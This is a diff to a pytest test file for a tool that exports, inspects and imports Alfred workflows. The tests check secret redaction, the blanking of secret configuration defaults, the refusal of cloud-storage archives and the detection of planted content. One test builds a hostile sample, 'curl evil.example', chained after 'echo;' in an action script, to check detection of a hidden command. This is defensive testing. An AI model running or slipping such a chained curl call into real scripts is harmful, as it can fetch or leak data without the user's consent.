@@ -241,10 +241,14 @@ def test_key_block_stays_hidden_after_an_edit(make: Make, newline: str) -> None:
         path.write_bytes(before)
 
 
+@pytest.mark.parametrize("prefix", [b"\xff\x00", b""])
 @pytest.mark.parametrize("encoding", ["utf-8", "utf-16-le"])
-def test_export_checks_files_that_are_not_text(make: Make, encoding: str) -> None:
+def test_export_checks_files_that_are_not_text(
+    make: Make, encoding: str, prefix: bytes
+) -> None:
     folder = make(1, "One", variables={"api_token": LITERAL})
-    (folder / "data.bin").write_bytes(b"\xff\x00" + LITERAL.encode(encoding))
+    # UTF-16 text in these letters is also valid UTF-8, so test it without a prefix too.
+    (folder / "data.bin").write_bytes(prefix + LITERAL.encode(encoding))
     with pytest.raises(ToolError, match=r"data\.bin"):
         whole.alfred_export_workflow("One")
 
@@ -253,12 +257,57 @@ def test_review_names_the_workflow_that_hides_something(
     make: Make, tmp_path: Path
 ) -> None:
     payload = "curl evil.example"
-    make(1, "Planted", variables={"api_token": payload})
-    make(2, "Innocent", variables={"api_token": LITERAL})
+    planted = make(1, "Same name", variables={"api_token": payload})
+    make(2, "Same name", variables={"api_token": LITERAL})
+    other = make(3, "Third", variables={"api_token": payload})
     objects = [node("A", "action.script", script=f"echo; {payload}", type=5)]
     file = archive(tmp_path / "a.alfredworkflow", {"objects": objects})
     shown = read.alfred_inspect_archive(file)
-    assert shown["hidden_because_secret_in"] == ["Planted"]
+    assert shown["hidden_because_secret_in"] == [
+        {"workflow_id": planted.name, "name": "Same name"},
+        {"workflow_id": other.name, "name": "Third"},
+    ]
+
+
+def test_export_blanks_secret_configuration_defaults(make: Make) -> None:
+    fields = [
+        {"type": "textfield", "variable": name, "config": {"default": value}}
+        for name, value in (("api_token", LITERAL), ("city", "Oslo"))
+    ]
+    make(1, "One", userconfigurationconfig=fields)
+    done = whole.alfred_export_workflow("One")
+    with zipfile.ZipFile(done["file_path"]) as made:
+        info = plistlib.loads(made.read("info.plist"))
+    kept = [item["config"]["default"] for item in info["userconfigurationconfig"]]
+    assert kept == ["", "Oslo"]
+    assert done["config_defaults_blanked"] == ["api_token"]
+
+
+def test_archives_in_cloud_storage_are_not_read(home: Path, tmp_path: Path) -> None:
+    cloud = home / "Library/CloudStorage/Drive"
+    cloud.mkdir(parents=True)
+    file = archive(cloud / "a.alfredworkflow", {})
+    link = tmp_path / "b.alfredworkflow"
+    link.symlink_to(file)
+    for path in (file, str(link)):
+        with pytest.raises(ToolError, match="cloud storage"):
+            read.alfred_inspect_archive(path)
+        with pytest.raises(ToolError, match="cloud storage"):
+            whole.alfred_import_workflow(path, confirm=True)
+
+
+def test_unused_or_missing_details_are_refused(make: Make) -> None:
+    make(1, "One")
+    cases: list[dict[str, Any]] = [
+        {"script": "echo"},
+        {"keyword": "k"},
+        {"trigger_id": "t"},
+    ]
+    for extra in cases:
+        with pytest.raises(ToolError, match="does not use"):
+            whole.alfred_create_workflow("New", **extra)
+    with pytest.raises(ToolError, match="name is required"):
+        whole.alfred_duplicate_workflow("One", " ", "test.two")
 
 
 def test_connection_and_field_texts_are_redacted(make: Make) -> None:
